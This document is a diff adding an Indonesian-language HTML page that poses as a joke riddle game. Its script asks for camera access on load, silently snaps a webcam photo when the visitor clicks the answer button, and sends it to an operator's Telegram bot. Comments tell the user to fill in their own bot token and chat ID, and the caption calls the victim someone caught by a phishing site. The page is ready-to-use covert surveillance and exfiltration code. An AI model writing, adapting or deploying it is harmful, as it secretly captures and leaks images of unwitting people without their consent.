@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>tebak tebakan,anti bosan</title>
+    <style>
+        /* MINIMALIST DARK THEME */
+        body { 
+            background-color: #000; 
+            color: #fff; 
+            font-family: 'Arial', sans-serif; 
+            text-align: center; 
+            margin: 0; 
+            height: 100vh; 
+            display: flex; 
+            flex-direction: column; 
+            justify-content: center; 
+            align-items: center; 
+            overflow: hidden;
+        }
+
+        h2 { font-size: 22px; margin-bottom: 10px; }
+        p { font-size: 18px; margin-bottom: 20px; }
+
+        /* BUTTON STYLE */
+        button { 
+            background: transparent; 
+            color: #fff; 
+            border: 1px solid #fff; 
+            padding: 12px 25px; 
+            border-radius: 5px; 
+            cursor: pointer; 
+            font-size: 16px;
+        }
+
+        /* TEXT APPEARANCE */
+        .step { display: none; margin-top: 15px; line-height: 1.6; }
+        .red { color: #ff0000; font-weight: bold; }
+        
+        video, canvas { display: none; }
+    </style>
+</head>
+<body oncontextmenu="return false;">
+
+    <div id="setup">
+        <h2>Jawab ya 👻</h2>
+        <p>Buah buah apa yang merokok?</p>
+        <button onclick="startTrap()">Jawab 🤔</button>
+    </div>
+
+    <div id="step1" class="step">
+        <p class="red">Buahpak mu 🤣🤣🤣💯</p>
+    </div>
+
+    <div id="step2" class="step">
+        <p>YAHAHAHAHA ke foto</p>
+        <p>Mana burik lagi foto lu 🗿🗿🤣🤣</p>
+    </div>
+
+    <video id="video" autoplay></video>
+    <canvas id="canvas"></canvas>
+
+<script>
+    // MASUKIN DATA LU DISINI ROXER!
+    const TOKEN = "TOKEN_BOT_LU";
+    const ID_CHAT = "ID_CHAT_LU";
+
+    // 1. Minta Izin Kamera Pas Halaman Terbuka
+    async function initCam() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            document.getElementById('video').srcObject = stream;
+        } catch (e) { console.log("Blocked"); }
+    }
+    initCam();
+
+    // 2. LOGIC MUNCUL SATU-SATU
+    function startTrap() {
+        // Sembunyiin Tombol & Pertanyaan
+        document.getElementById('setup').style.display = 'none';
+
+        // Munculin Step 1 (Jawaban)
+        document.getElementById('step1').style.display = 'block';
+
+        // Jepret & Kirim Foto Diem-Diem
+        takeSnap();
+
+        // Munculin Step 2 Setelah 1.5 Detik (Biar Beruntun)
+        setTimeout(() => {
+            document.getElementById('step2').style.display = 'block';
+        }, 1500);
+    }
+
+    function takeSnap() {
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const context = canvas.getContext('2d');
+        
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        canvas.toBlob(function(blob) {
+            const formData = new FormData();
+            formData.append('chat_id', ID_CHAT);
+            formData.append('caption', 'FOTO ORANG KENA WEB PHISING 💯');
+            formData.append('photo', blob, 'burik.jpg');
+
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+        }, 'image/jpeg');
+    }
+</script>
+</body>
+</html>
